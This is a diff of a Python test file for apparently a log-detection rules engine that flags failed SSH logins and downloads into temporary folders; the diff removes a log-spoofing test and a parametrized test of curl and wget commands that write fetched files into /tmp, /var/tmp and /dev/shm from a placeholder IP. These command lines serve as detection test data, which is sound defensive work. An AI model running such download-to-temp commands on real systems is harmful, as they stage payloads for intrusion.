@@ -343,7 +343,7 @@ def test_a_file_that_is_too_large(tmp_path):
     assert problem(path) == (path, "more than 1,000,000 bytes")
 
 
-# --- the rules of this project
+# --- the rules of this project. Their own test events are in rules/*.tests.jsonl
 
 
 @pytest.fixture(scope="module")
@@ -361,33 +361,6 @@ def test_our_rules_and_the_demo(ours):
     events = [parse_line(line.encode(), NOON) for line in demo()[:8]]
     failed, download = "Failed SSH login", "Download to a folder for temporary files"
     assert [titles(ours, each) for each in events] == [[failed]] * 4 + [[], [download], [], []]
-
-
-def test_a_user_name_cannot_look_like_a_message(ours):
-    def ssh(message):
-        return titles(ours, event(process_name="sshd-session", message=message))
-
-    assert ssh("Failed password for root from 192.0.2.1 port 1 ssh2") == ["Failed SSH login"]
-    # He can choose the end of the line, but not the beginning.
-    assert ssh("Accepted password for Failed password for root from 192.0.2.1 port 1") == []
-
-
-@pytest.mark.parametrize(
-    ("command", "found"),
-    [
-        ("curl -o /tmp/x http://192.0.2.1/x", True),
-        ("/usr/bin/wget\t-P /dev/shm http://192.0.2.1/x", False),  # "/dev/shm", and not in it
-        ("/usr/bin/wget\t-P /dev/shm/ http://192.0.2.1/x", True),
-        ("curl \\\n -o /var/tmp/x http://192.0.2.1/x", True),
-        ("curl http://192.0.2.1/x", False),
-        ("ls /tmp/curl /tmp/", False),
-        ("echo curl /tmp/", False),
-    ],
-)
-def test_download(ours, command, found):
-    start = {"event_category": "process", "event_type": "start"}
-    names = titles(ours, event(process_command_line=command, **start))
-    assert bool(names) is found
 
 
 def test_an_attacker_who_hides_behind_spaces(ours):
